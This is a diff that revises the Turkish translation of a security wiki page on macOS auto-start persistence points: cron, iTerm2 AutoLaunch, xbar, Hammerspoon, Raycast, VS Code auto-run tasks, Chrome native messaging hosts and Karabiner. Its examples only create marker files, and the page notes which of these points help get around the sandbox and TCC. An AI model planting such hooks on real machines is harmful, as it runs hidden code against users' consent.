-Sistem cron daemon'ının launchd plist dosyasında `/usr/lib/cron/tabs` için bir `QueueDirectories` girdisi bulunur; yüklenmiş kullanıcı crontab'ları burada tutulur. Diğer kullanıcıların crontab'larını incelemek için root yetkisi gerekir:
+Sistem cron arka plan programının launchd plist'inde `QueueDirectories` girdisi olarak `/usr/lib/cron/tabs` bulunur; yüklü kullanıcı crontab'ları burada tutulur. Diğer kullanıcıların crontab'larını incelemek için root gerekir:
 
 ```bash
 plutil -p /System/Library/LaunchDaemons/com.vix.cron.plist
 ls -ld /usr/lib/cron/tabs
 ```
 
-Atılabilir bir hesapta, yalnızca işaretleyici içeren bir kullanıcı cron girdisi `crontab` ile yüklenip gözlemlendikten sonra kaldırılabilir. `crontab <file>` **hesabın mevcut crontab'ının tamamını değiştirir**; hesap atılabilir değilse crontab'ı kaydedip geri yükleyin:<sup>[[10]](#references)</sup>
+Atılabilir bir hesapta, yalnızca işaretleyici içeren bir kullanıcı cron girdisi `crontab` ile yüklenip gözlemlendikten sonra kaldırılabilir. `crontab <file>` çalıştırmak **hesabın mevcut crontab'ının tamamını değiştirir**; hesap atılabilir değilse önce yedekleyip sonra geri yükleyin:<sup>[[10]](#references)</sup>
 
 ```bash
 lab=$(mktemp -d)
@@ -573,24 +573,24 @@ test -e "$lab/ran" && echo 'cron fired'
 
 ### iTerm2
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0002/](https://theevilbit.github.io/beyond/beyond_0002/)<sup>[[11]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0002/](https://theevilbit.github.io/beyond/beyond_0002/)<sup>[[11]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-- TCC bypass: [✅](https://emojipedia.org/check-mark-button)
-  - iTerm2'ye önceden TCC izinleri verilmiş olurdu
+- Korumalı alanı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+- TCC atlatma: [✅](https://emojipedia.org/check-mark-button)
+  - iTerm2'nin daha önce TCC izinleri vardı
 
-#### Konumlar
+#### <span class="translation-source-anchor" id="locations-2"></span>Konumlar
 
 - **`~/Library/Application Support/iTerm2/Scripts/AutoLaunch`**
-  - **Tetikleyici**: Bu klasörde uygun bir Python API script'i varken iTerm2'yi başlatmak
+  - **Tetikleyici**: Bu klasörde uygun bir Python API betiği varken iTerm2'yi başlatın
 - **`~/Library/Application Support/iTerm2/Scripts/AutoLaunch.scpt`**
-  - **Tetikleyici**: iTerm2'yi başlatmak; AppleScript başlangıç kancası ayrıca belgelenmiştir
+  - **Tetikleyici**: iTerm2'yi başlatın; AppleScript başlangıç kancası ayrıca belgelenmiştir
 - **`~/Library/Preferences/com.googlecode.iterm2.plist`**
-  - **Tetikleyici**: Komutu veya başlangıç metni payload'ı çalıştıran profile sahip bir oturum oluşturmak
+  - **Tetikleyici**: Komutu veya başlangıç metni yükü çağıran profile sahip bir oturum oluşturun
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-8"></span>Açıklama ve İstismar
 
-[Mevcut iTerm2 Python API kılavuzu](https://iterm2.com/python-api/tutorial/running.html#auto-run-scripts), `~/Library/Application Support/iTerm2/Scripts/AutoLaunch` konumundaki **Python** script'lerinin otomatik çalıştırılmasını belgeliyor. Bu klasördeki rastgele bir çalıştırılabilir `.sh` dosyasının çalıştığını doğrulamıyor. Geçici bir hesapta bunu `~/Library/Application Support/iTerm2/Scripts/AutoLaunch/ht-marker.py` adıyla kaydedin:
+[iTerm2'nin güncel Python API kılavuzu](https://iterm2.com/python-api/tutorial/running.html#auto-run-scripts), `~/Library/Application Support/iTerm2/Scripts/AutoLaunch` içindeki otomatik çalıştırılan **Python** betiklerini belgeliyor. Bu, bu klasördeki rastgele bir çalıştırılabilir `.sh` dosyasının çalıştığını göstermez. Atılabilir bir hesapta bunu şu adla kaydedin: `~/Library/Application Support/iTerm2/Scripts/AutoLaunch/ht-marker.py`
 
 ```python
 import iterm2
@@ -602,21 +602,21 @@ async def main(connection):
 iterm2.run_until_complete(main)
 ```
 
-[Güncel iTerm2 AppleScript kılavuzu](https://iterm2.com/documentation-scripting.html), `~/Library/Application Support/iTerm2/Scripts/AutoLaunch.scpt` konumunu ayrıca belgeler; modern klasör mevcut olmadığında eski `~/Library/Application Support/iTerm/Scripts/AutoLaunch.scpt` konumu yedek olarak kullanılır. Yalnızca işaretleyici içeren bir AppleScript şöyledir:
+[iTerm2'nin güncel AppleScript kılavuzu](https://iterm2.com/documentation-scripting.html) ayrıca `~/Library/Application Support/iTerm2/Scripts/AutoLaunch.scpt` konumunu belgeliyor, modern klasör mevcut olmadığında eski `~/Library/Application Support/iTerm/Scripts/AutoLaunch.scpt` konumuna geri dönüş seçeneğiyle. Yalnızca işaretleyici içeren bir AppleScript şöyledir:
 
 ```applescript
 do shell script "touch /tmp/iterm2-autolaunchscpt"
 ```
 
-Bu script örnekleri, etkin masaüstü oturumunda çalıştırılmadı; iTerm2'nin belgelerine göre kontrol edildi. Geçici bir hesapta test ettikten sonra test scriptini ve sırasıyla `/tmp/ht-iterm-autolaunch-marker` veya `/tmp/iterm2-autolaunchscpt` dosyasını kaldırın.
+Bu betik örnekleri etkin masaüstü oturumunda çalıştırılmadı; iTerm2 belgeleriyle karşılaştırılarak doğrulandı. Atılabilir bir hesapta test ettikten sonra test betiğini ve sırasıyla `/tmp/ht-iterm-autolaunch-marker` ya da `/tmp/iterm2-autolaunchscpt` dosyasını kaldırın.
 
-**`~/Library/Preferences/com.googlecode.iterm2.plist`** konumundaki iTerm2 tercihleri, bir profil komutu veya başlangıç metni belirtebilir. İkincisi bir oturuma yazılır; çalıştırılması, metni yorumlayan bir shell'e bağlıdır. [iTerm2'nin profil belgeleri](https://iterm2.com/documentation-preferences-profiles-general.html), bu profile sahip yeni bir oturum oluşturulduğunda çalıştırılan komutu açıklar.
+**`~/Library/Preferences/com.googlecode.iterm2.plist`** konumundaki iTerm2 tercihleri bir profil komutu veya başlangıç metni belirtebilir. İkincisi bir oturuma yazılır; çalıştırılması, onu yorumlayan bir kabuğa bağlıdır. [iTerm2'nin profil belgeleri](https://iterm2.com/documentation-preferences-profiles-general.html), bu profile sahip yeni bir oturum oluşturulduğunda çalıştırılan komutu açıklar.
 
 Bu ayar iTerm2 ayarlarından yapılandırılabilir:
 
 <figure><img src="../images/image (37).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Komut tercihlerde de görünür:
+Komut tercihlere de yansır:
 
 ```bash
 plutil -p com.googlecode.iterm2.plist
@@ -628,25 +628,25 @@ plutil -p com.googlecode.iterm2.plist
       "Initial Text" => "touch /tmp/iterm-start-command"
 ```
 
-Güvenli bir değerlendirme için iTerm2 ayarlarında seçilen profili inceleyin veya tercih dosyasının bir kopyasını okuyun. Canlı bir profilde `Initial Text` değerini değiştirmek kullanıcının oturumlarını etkilerdi; bu nedenle araştırma Mac'inde hiçbir tercih değiştirilmedi.
+Güvenli bir değerlendirme için iTerm2 ayarlarında seçilen profili inceleyin veya tercih dosyasının bir kopyasını okuyun. Etkin bir profilde `Initial Text` değerini değiştirmek kullanıcının oturumlarını etkilerdi; bu nedenle araştırma Mac’inde hiçbir tercih değiştirilmedi.
 
 ### xbar
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0007/](https://theevilbit.github.io/beyond/beyond_0007/)<sup>[[12]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0007/](https://theevilbit.github.io/beyond/beyond_0007/)<sup>[[12]](#references)</sup>
 
-- Sandbox'i bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak xbar'ın kurulu olması gerekir
-- TCC bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Accessibility izinleri ister
+- Sandbox’ı atlatmak için yararlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak xbar’ın yüklü olması gerekir
+- TCC atlatma: [✅](https://emojipedia.org/check-mark-button)
+  - Erişilebilirlik izinleri ister
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-8"></span>Konum
 
 - **`~/Library/Application\ Support/xbar/plugins/`**
-  - **Tetikleyici**: xbar çalıştırıldığında
+  - **Tetikleyici**: xbar çalıştırıldıktan sonra
 
-#### Açıklama
+#### <span class="translation-source-anchor" id="description-1"></span>Açıklama
 
-Popüler [**xbar**](https://github.com/matryer/xbar) programı kuruluysa, xbar başlatıldığında çalıştırılacak bir shell script'i **`~/Library/Application\ Support/xbar/plugins/`** konumuna yazmak mümkündür:<sup>[[12]](#references)</sup>
+Popüler [**xbar**](https://github.com/matryer/xbar) programı yüklüyse, **`~/Library/Application\ Support/xbar/plugins/`** konumuna xbar başlatıldığında çalıştırılacak bir kabuk betiği yazmak mümkündür:<sup>[[12]](#references)</sup>
 
 ```bash
 cat > "$HOME/Library/Application Support/xbar/plugins/a.sh" << EOF
@@ -658,23 +658,23 @@ chmod +x "$HOME/Library/Application Support/xbar/plugins/a.sh"
 
 ### Hammerspoon
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0008/](https://theevilbit.github.io/beyond/beyond_0008/)<sup>[[13]](#references)</sup>
+**Yazı**: [https://theevilbit.github.io/beyond/beyond_0008/](https://theevilbit.github.io/beyond/beyond_0008/)<sup>[[13]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak Hammerspoon kurulu olmalıdır
-- TCC bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Accessibility izinleri ister
+- Sandbox’ı atlatmak için yararlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak Hammerspoon’ın yüklü olması gerekir
+- TCC atlatma: [✅](https://emojipedia.org/check-mark-button)
+  - Erişilebilirlik izinleri ister
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-9"></span>Konum
 
 - **`~/.hammerspoon/init.lua`**
-  - **Tetikleyici**: hammerspoon çalıştırıldığında
+  - **Tetikleyici**: Hammerspoon çalıştırıldıktan sonra
 
-#### Açıklama
+#### <span class="translation-source-anchor" id="description-2"></span>Açıklama
 
-[**Hammerspoon**](https://github.com/Hammerspoon/hammerspoon), işlemleri için **LUA betik dilinden** yararlanan bir **macOS** otomasyon platformudur. Özellikle, tüm AppleScript kodlarının entegre edilmesini ve shell script'lerinin çalıştırılmasını destekleyerek betik oluşturma yeteneklerini önemli ölçüde geliştirir.<sup>[[13]](#references)</sup>
+[**Hammerspoon**](https://github.com/Hammerspoon/hammerspoon), işlemleri için **macOS** otomasyon platformu olarak **LUA betik dilinden** yararlanır. Özellikle, tüm AppleScript kodlarının entegrasyonunu ve kabuk betiklerinin çalıştırılmasını destekleyerek betik yazma olanaklarını önemli ölçüde artırır.<sup>[[13]](#references)</sup>
 
-Uygulama tek bir dosyayı, `~/.hammerspoon/init.lua`, arar ve başlatıldığında bu dosyadaki betik çalıştırılır.
+Uygulama `~/.hammerspoon/init.lua` adlı tek bir dosyayı arar ve başlatıldığında bu betik çalıştırılır.
 
 ```bash
 mkdir -p "$HOME/.hammerspoon"
@@ -685,36 +685,36 @@ EOF
 
 ### BetterTouchTool
 
-- Sandbox'ı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak BetterTouchTool yüklü olmalıdır
-- TCC bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Automation-Shortcuts ve Accessibility izinleri ister
+- Korumalı alanı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak BetterTouchTool yüklü olmalı
+- TCC'yi aşma: [✅](https://emojipedia.org/check-mark-button)
+  - Otomasyon-Kestirmeler ve Erişilebilirlik izinlerini ister
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-10"></span>Konum
 
-- Etkinleştirilmiş bir BetterTouchTool preset'i tarafından **zaten referans verilen** bir script dosyası veya `~/Library/Application Support/BetterTouchTool/` altındaki preset yapılandırması. Kesin script yolu, preset'in nasıl yapılandırıldığına bağlıdır.
+- Etkin bir BetterTouchTool ön ayarı tarafından **daha önce başvurulmuş** bir betik dosyası veya söz konusu ön ayarın `~/Library/Application Support/BetterTouchTool/` altındaki yapılandırması. Betiğin tam yolu, ön ayarın nasıl yapılandırıldığına bağlıdır.
 
-[BetterTouchTool'un action referansı](https://docs.folivora.ai/docs/actions/action-definitions/), shell-script ve background-command action'larını belgeler. İlgili preset etkinken yapılandırılmış klavye, fare, dokunma, widget veya başka bir event gerçekleşmelidir; [trigger kılavuzu](https://docs.folivora.ai/docs/configuration/new-trigger/) bu eşleştirmeyi gösterir. Application-support dizinindeki rastgele bir dosya trigger değildir. Harici, yazılabilir bir script yükleyen önceden yapılandırılmış bir action, yazma-yürütme hedefinin daha dar kapsamlı bir örneğidir. Kod, BetterTouchTool kullanıcısının hesabıyla ve macOS'taki mevcut izinlerine tabi olarak çalışır. Araştırma Mac'inde BetterTouchTool `/Applications` altında bulunmadığından yerel olarak hiçbir preset değiştirilmedi veya çalıştırılmadı.
+[BetterTouchTool'un eylem başvurusu](https://docs.folivora.ai/docs/actions/action-definitions/), kabuk betiği ve arka plan komutu eylemlerini belgeliyor. Yapılandırılan klavye, fare, dokunma, araç takımı veya başka bir olay, ilgili ön ayar etkinken gerçekleşmelidir; [tetikleyici kılavuzu](https://docs.folivora.ai/docs/configuration/new-trigger/) bu eşleştirmeyi gösterir. Uygulama destek dizinindeki rastgele bir dosya tetikleyici değildir. Harici, yazılabilir bir betiği yükleyen önceden yapılandırılmış bir eylem, yazmadan yürütmeye uzanan daha dar bir hedef oluşturur. Kod, BetterTouchTool kullanıcısının hesabı kapsamında ve macOS'ta gerçekten verilmiş izinlere tabi olarak çalışır. Araştırma Mac'inde `/Applications` konumunda BetterTouchTool bulunmadığından hiçbir ön ayar yerel olarak değiştirilmedi veya çalıştırılmadı.
 
 ### Alfred
 
-- Sandbox'ı atlatmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
-  - Ancak Alfred yüklü olmalıdır
-- TCC bypass: [✅](https://emojipedia.org/check-mark-button)
-  - Automation, Accessibility ve hatta Full-Disk Access izinleri ister
+- Korumalı alanı aşmak için kullanışlı: [✅](https://emojipedia.org/check-mark-button)
+  - Ancak Alfred yüklü olmalı
+- TCC'yi aşma: [✅](https://emojipedia.org/check-mark-button)
+  - Otomasyon, Erişilebilirlik ve hatta Tam Disk Erişimi izinlerini ister
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-11"></span>Konum
 
-- Yüklü bir Alfred workflow'u tarafından **zaten referans verilen** bir script veya dosya ya da kullanıcının yapılandırdığı `Alfred.alfredpreferences` dizinindeki workflow. Tercihler dizini eşitleniyor olabilir ve herkes için sabit bir yolu yoktur.
+- Yüklü bir Alfred iş akışı tarafından **daha önce başvurulmuş** bir betik veya dosya ya da kullanıcının yapılandırdığı `Alfred.alfredpreferences` dizinindeki söz konusu iş akışı. Tercihler dizini eşitlenebilir ve herkes için sabit, evrensel bir yolu yoktur.
 
-[Alfred'ın workflow kılavuzu](https://www.alfredapp.com/help/workflows/), Powerpack gereksinimini ve UI üzerinden yüklemeyi açıklar. Yüklü bir workflow'un hotkey, keyword veya yapılandırılmış başka bir trigger'ı çalışmalıdır; [Alfred'ın hotkey örneği](https://www.alfredapp.com/help/workflows/triggers/hotkey/creating-a-hotkey-workflow/) bir script action'ı gösterir. [Alfred'ın ortam referansı](https://www.alfredapp.com/help/workflows/script-environment-variables/), seçili tercihler yolunu `alfred_preferences` olarak sunar. Kaydedilmemiş bir workflow dosyasını rastgele bir dizine bırakmak, yükleneceğini veya çalıştırılacağını kanıtlamaz. Kod, oturum açmış Alfred kullanıcısının hesabıyla ve macOS'taki mevcut izinlerine tabi olarak çalışır. Araştırma Mac'inde Alfred `/Applications` altında bulunmadığından bu yol yalnızca belgelere dayanarak değerlendirildi.
+[Alfred'in iş akışı kılavuzu](https://www.alfredapp.com/help/workflows/), Powerpack gereksinimini ve arayüzü üzerinden yüklemeyi açıklıyor. Yüklü bir iş akışının kısayol tuşu, anahtar sözcüğü veya yapılandırılmış başka bir tetikleyicisi devreye girmelidir; [Alfred'in kısayol tuşu örneği](https://www.alfredapp.com/help/workflows/triggers/hotkey/creating-a-hotkey-workflow/) bir betik eylemini gösterir. [Alfred'in ortam değişkenleri başvurusu](https://www.alfredapp.com/help/workflows/script-environment-variables/), seçili tercihler yolunu `alfred_preferences` olarak sunar. Kayıtlı olmayan bir iş akışı dosyasını rastgele bir dizine bırakmak, yükleneceğini veya çalıştırılacağını kanıtlamaz. Kod, oturum açmış Alfred kullanıcısı olarak ve macOS'taki gerçek izinleriyle çalışır. Araştırma Mac'inde Alfred `/Applications` içinde bulunmadığından, bu yol yalnızca belgelere dayanarak değerlendirildi.
 
-### Raycast Script Commands ve extension yenileme
+### <span class="translation-source-anchor" id="raycast-script-commands-and-extension-refresh"></span>Raycast Script Commands ve uzantı yenileme
 
-- **Yazma hedefi:** Raycast Settings → Script Commands altında **önceden eklenmiş** bir dizindeki çalıştırılabilir bir script. Raycast, yeni oluşturulan rastgele bir dizini taramaz. [Raycast'in Script Commands kılavuzu](https://manual.raycast.com/script-commands) dizin kaydını açıklar.
-- **Trigger ve kimlik:** Kullanıcı dizine eklenmiş komutu çağırır, yapılandırılmış bir hotkey veya fallback komutu çağırır ya da Raycast, yapılandırılmış `@raycast.refreshTime` değerinde bir `inline` script'i yeniler. Script, oturum açmış Raycast kullanıcısının hesabıyla, yorumlayıcısı üzerinden çalışır. [Upstream metadata referansı](https://github.com/raycast/script-commands#metadata), otomatik yenilemeyi yalnızca inline komutlarla sınırlar; [Raycast'in extension manifest'i](https://github.com/raycast/extensions/blob/main/docs/information/manifest.md) ise yüklü `no-view` veya `menu-bar` extension komutları için ayrıca bir `interval` destekler. Normal bir script command eklemek tek başına zamanlama oluşturmaz.
+- **Yazma hedefi:** Raycast Ayarları → Script Commands altında **önceden eklenmiş** bir dizindeki yürütülebilir bir betik. Raycast, yeni oluşturulmuş gelişigüzel bir dizini taramaz. [Raycast'in Script Commands kılavuzu](https://manual.raycast.com/script-commands), dizin kaydını açıklar.
+- **Tetikleyici ve kimlik:** Kullanıcı dizine eklenmiş komutu çağırır, yapılandırılmış bir kısayol tuşu veya yedek yöntem komutu çağırır ya da Raycast, yapılandırılmış `inline` betiği `@raycast.refreshTime` aralığında yeniler. Betik, yorumlayıcısı aracılığıyla oturum açmış Raycast kullanıcısı olarak çalışır. [Yukarı akış meta veri başvurusu](https://github.com/raycast/script-commands#metadata), otomatik yenilemeyi yalnızca satır içi komutlarla sınırlar; [Raycast'in uzantı manifesti](https://github.com/raycast/extensions/blob/main/docs/information/manifest.md) ise ayrıca yüklü `no-view` veya `menu-bar` uzantı komutları için bir `interval` özelliğini destekler. Normal bir betik komutu eklemek tek başına zamanlama oluşturmaz.
 
-Kaydedilmiş bir script dizini bulunan, atılabilir bir hesap için yalnızca işaretleyici oluşturan bir inline script şöyledir:
+Kayıtlı bir betik dizinine sahip, geçici bir hesap için yalnızca işaretleyici içeren satır içi betik şöyledir:
 
 ```bash
 #!/bin/bash
@@ -726,15 +726,15 @@ Kaydedilmiş bir script dizini bulunan, atılabilir bir hesap için yalnızca i�
 echo ready
 ```
 
-Dosyayı kayıtlı dizine kaydedin, çalıştırılabilir yapın ve Raycast'in yenilemesini sağlayın. Ardından bu dosyayı ve `/tmp/ht-raycast-refresh-marker` dosyasını kaldırın. Araştırma Mac'inde Raycast, alışılmış `/Applications` adı altında bulunamadığından bu işlem belgelere dayanıyor ve yerel olarak çalıştırılmadı. Accessibility, Automation ve dosya izinleri macOS izin istemlerine tabidir.
+Betik dosyasını kayıtlı dizine kaydedin, yürütülebilir yapın ve Raycast'in yenilemesini bekleyin. Ardından bu dosyayı ve `/tmp/ht-raycast-refresh-marker` dosyasını kaldırın. Araştırma Mac'inde Raycast, olağan `/Applications` adıyla bulunamadığından, bu bilgi belgelere dayanır ve yerel olarak çalıştırılmamıştır. Erişilebilirlik, Otomasyon ve dosya izinleri macOS izin istemlerine tabidir.
 
-### Visual Studio Code otomatik workspace görevleri
+### <span class="translation-source-anchor" id="visual-studio-code-automatic-workspace-tasks"></span>Visual Studio Code otomatik çalışma alanı görevleri
 
-- **Yazılacak hedef:** Kullanıcının açacağı bir workspace içindeki `.vscode/tasks.json`.
-- **Tetikleyici:** VS Code'da bu workspace'in açılması; ancak yalnızca klasöre güvenilmişse **ve** otomatik görevlere izin verilmişse çalışır. Güvenilmeyen bir workspace hiçbir zaman otomatik görev çalıştırmaz; varsayılan ayar, ilk otomatik çalıştırmadan önce kullanıcıya sorar. [VS Code görev belgeleri](https://code.visualstudio.com/docs/debugtest/tasks#_run-behavior) ve [Workspace Trust belgeleri](https://code.visualstudio.com/docs/editing/workspaces/workspace-trust) bu iki koşulu açıklar.
-- **Yürütme kimliği:** Yapılandırılmış görev süreci aracılığıyla VS Code kullanıcısının hesabı. Bu, oturum açma kalıcılığı değil, uygulamaya özgü yürütmedir.
+- **Yazma hedefi:** Kullanıcının açacağı bir çalışma alanının içindeki `.vscode/tasks.json`.
+- **Tetikleyici:** Bu çalışma alanını VS Code'da açmak; ancak yalnızca klasöre güveniliyorsa **ve** otomatik görevlere izin verilmişse. Güvenilmeyen bir çalışma alanı otomatik görevleri hiçbir zaman çalıştırmaz; varsayılan ayar, ilk otomatik çalıştırmadan önce kullanıcıdan onay ister. [VS Code görev belgeleri](https://code.visualstudio.com/docs/debugtest/tasks#_run-behavior) ve [Çalışma Alanı Güveni belgeleri](https://code.visualstudio.com/docs/editing/workspaces/workspace-trust) her iki koşulu da açıklar.
+- **Çalıştırma kimliği:** Yapılandırılmış görev süreci aracılığıyla VS Code kullanıcısının hesabı. Bu, uygulamaya özgü bir çalıştırmadır; oturum açma kalıcılığı değildir.
 
-**Yeni ve geçici bir workspace** içinde, `.vscode/tasks.json` dosyasına yalnızca işaretleyici içeren şu görevi ekleyin:
+**Yeni, geçici bir çalışma alanına** yalnızca işaretleyici içeren şu görevi `.vscode/tasks.json` dosyasına ekleyin:
 
 ```json
 {
@@ -752,15 +752,15 @@ Dosyayı kayıtlı dizine kaydedin, çalıştırılabilir yapın ve Raycast'in y
 }
 ```
 
-Güvenilir çalışma alanını açıp otomatik görevlere izin verdikten sonra `.autostart-task-ran` dosyasını kontrol edin. Temizlemek için görev girdisini ve işaretçi dosyasını kaldırın. **Bu, Microsoft'un belgeleri ve yüklü VS Code 1.139.1 paketi temel alınarak doğrulandı; etkin masaüstü oturumunda çalıştırılmadı.**
+Güvenilen çalışma alanını açıp otomatik görevlere izin verdikten sonra `.autostart-task-ran` dosyasının oluşup oluşmadığını kontrol edin. Temizlemek için görev girdisini ve işaretleyici dosyasını kaldırın. **Bu, Microsoft belgeleri ve kurulu VS Code 1.139.1 paketi üzerinden doğrulandı; etkin masaüstü oturumunda çalıştırılmadı.**
 
-### Chrome native messaging host'ları
+### <span class="translation-source-anchor" id="chrome-native-messaging-hosts"></span>Chrome yerel mesajlaşma sunucuları
 
 - **Yazma hedefi:** Geçerli kullanıcı için `~/Library/Application Support/Google/Chrome/NativeMessagingHosts/<host-name>.json` veya tüm kullanıcılar için `/Library/Google/Chrome/NativeMessagingHosts/<host-name>.json` (yönetici yazma izni gerekir). Chromium ve Chrome for Testing farklı dizinler kullanır; [Chrome'un güncel yol tablosuna](https://developer.chrome.com/docs/extensions/develop/concepts/native-messaging#native-messaging-host-location) bakın.
-- **Tetikleyici:** `nativeMessaging` iznine sahip yüklü bir Chrome uzantısı, manifestteki tam host adını kullanarak `chrome.runtime.connectNative()` veya `chrome.runtime.sendNativeMessage()` çağrısı yapar. Ardından Chrome, host yürütülebilir dosyasını başlatır. Chrome'u tek başına açmak yeni ve rastgele bir native host'u çalıştırmaz; çağrı yapan bir uzantı olmadan manifest oluşturmak hiçbir şey yapmaz. [Chrome'un native messaging kılavuzu](https://developer.chrome.com/docs/extensions/develop/concepts/native-messaging) bu el sıkışmasını açıklar.
-- **Yürütme kimliği:** Chrome kullanıcısının hesabı. Manifest, yürütülebilir dosyanın mutlak yolunu belirtmeli ve çağrı yapan uzantı kaynağına açıkça izin vermelidir.
+- **Tetikleyici:** `nativeMessaging` iznine sahip, yüklü bir Chrome uzantısı; manifestteki tam ana makine adını kullanarak `chrome.runtime.connectNative()` veya `chrome.runtime.sendNativeMessage()` çağrısı yapar. Chrome daha sonra ana makine yürütülebilir dosyasını başlatır. Chrome'u tek başına açmak, rastgele yeni bir yerel ana makineyi çalıştırmaz; çağrı yapan bir uzantı olmadan manifest oluşturmak hiçbir şey yapmaz. [Chrome'un yerel mesajlaşma kılavuzu](https://developer.chrome.com/docs/extensions/develop/concepts/native-messaging) bu el sıkışma sürecini açıklar.
+- **Yürütme kimliği:** Chrome kullanıcısının hesabı. Manifestte mutlak bir yürütülebilir dosya yolu belirtilmeli ve çağrı yapan uzantının kaynağına açıkça izin verilmelidir.
 
-Test uzantısının bulunduğu, kullan-at amaçlı bir tarayıcı hesabında aşağıdaki iki dosya, yazmadan yürütmeye bağlantıyı gösterir. Manifest dosyasının adı `name` değeriyle eşleşmeli ve `TEST_EXTENSION_ID`, uzantının gerçek kimliğiyle değiştirilmelidir:
+Tek kullanımlık bir tarayıcı hesabında, bir test uzantısıyla aşağıdaki dosya çifti yazma işleminden yürütmeye uzanan bağlantıyı gösterir. Manifestin dosya adı `name` ile eşleşmeli ve `TEST_EXTENSION_ID` yerine bu uzantının gerçek kimliği yazılmalıdır:
 
 ```json
 {
@@ -772,7 +772,7 @@ Test uzantısının bulunduğu, kullan-at amaçlı bir tarayıcı hesabında aş
 }
 ```
 
-Bu JSON'u `~/Library/Application Support/Google/Chrome/NativeMessagingHosts/org.hacktricks.marker.json` olarak kaydedin. Manifestteki `path` konumunda bulunan yalnızca işaretleyici amaçlı yürütülebilir dosya şunları içerebilir:
+Bu JSON'u `~/Library/Application Support/Google/Chrome/NativeMessagingHosts/org.hacktricks.marker.json` olarak kaydedin. Manifestteki `path` konumundaki yalnızca işaretçi oluşturan yürütülebilir dosyanın içeriği şöyle olabilir:
 
 ```sh
 #!/bin/sh
@@ -780,15 +780,15 @@ Bu JSON'u `~/Library/Application Support/Google/Chrome/NativeMessagingHosts/org.
 exit 0
 ```
 
-Test extension, service worker'ından veya extension sayfasından `chrome.runtime.sendNativeMessage('org.hacktricks.marker', {ping: 1})` çağrısını yaptıktan sonra marker, host'un başlatıldığını kanıtlar. Bu minimal host, Chrome'un uzunluk önekli yanıt protokolünü uygulamadığından marker yazıldıktan sonra extension bir mesajlaşma hatası bildirebilir. Temizlemek için test manifest'ini, host'u ve marker'ı kaldırın. macOS 26.5.2'de Chrome uygulaması ve her iki manifest dizini mevcuttu; **etkin Chrome profiline dokunulmadı ve profil kullanılmadı**.
+Test uzantısı hizmet çalışanından veya uzantı sayfasından `chrome.runtime.sendNativeMessage('org.hacktricks.marker', {ping: 1})` çağrısı yaptıktan sonra, işaretçi ana makinenin başlatıldığını kanıtlar. Bu asgari ana makine, Chrome'un uzunluk önekli yanıt protokolünü uygulamaz; bu nedenle işaretçi yazıldıktan sonra uzantı bir mesajlaşma hatası bildirebilir. Temizlemek için test manifestini, ana makineyi ve işaretçiyi kaldırın. macOS 26.5.2'de Chrome uygulaması ve her iki manifest dizini mevcuttu; **etkin Chrome profili değiştirilmedi veya kullanılmadı**.
 
-### Karabiner-Elements tuş olayı komutları
+### <span class="translation-source-anchor" id="karabiner-elements-key-event-commands"></span>Karabiner-Elements tuş olayı komutları
 
-- **Yazma hedefi:** Karabiner-Elements'in kurulu ve çalışır durumda olduğu bir hesapta `~/.config/karabiner/karabiner.json`. [Karabiner's file-location guide](https://karabiner-elements.pqrs.org/docs/json/location/) uygulamanın bu dosyayı izlediğini ve dosyaya yazıldıktan sonra yeniden yüklediğini belirtir. `assets/complex_modifications` içindeki JSON dosyaları yalnızca içe aktarılabilir hazır ayarlardır; bir dosyayı yalnızca bu dizine yazmak kuralı etkinleştirmez.
-- **Tetikleyici:** Kural etkinleştirildikten sonra yapılandırılan tuş olayı. [`to.shell_command` reference](https://karabiner-elements.pqrs.org/docs/json/complex-modifications-manipulator-definition/to/shell-command/) komut çalıştırmayı açıklar. Bu, oturum açılışında veya her dosya yazıldığında kod çalıştırılması değildir.
-- **Çalıştırma kimliği:** Karabiner'ın kullanıcı sürecini çalıştıran oturum açmış kullanıcı. Uygulamanın kendi izinleri ve varsa TCC erişimi uygulamaya ve sürüme bağlıdır.
+- **Yazma hedefi:** Karabiner-Elements'in yüklü ve çalışır durumda olduğu bir hesaptaki `~/.config/karabiner/karabiner.json`. [Karabiner'in dosya konumu kılavuzunda](https://karabiner-elements.pqrs.org/docs/json/location/), uygulamanın bu dosyayı izlediği ve yazma işleminden sonra yeniden yüklediği belirtiliyor. `assets/complex_modifications` dizinindeki JSON dosyaları yalnızca içe aktarılabilir hazır ayarlardır; oraya bir dosya yazmak tek başına bir kuralı etkinleştirmez.
+- **Tetikleyici:** Kural etkinleştirildikten sonra yapılandırılan tuş olayı. [`to.shell_command` başvurusu](https://karabiner-elements.pqrs.org/docs/json/complex-modifications-manipulator-definition/to/shell-command/) komut yürütmeyi açıklar. Bu, oturum açıldığında veya her dosya yazma işleminde kod yürütülmesi değildir.
+- **Yürütme kimliği:** Karabiner'in kullanıcı sürecini çalıştıran oturum açmış kullanıcı. Uygulamanın kendi izinleri ve varsa TCC erişimi uygulamaya ve sürüme bağlıdır.
 
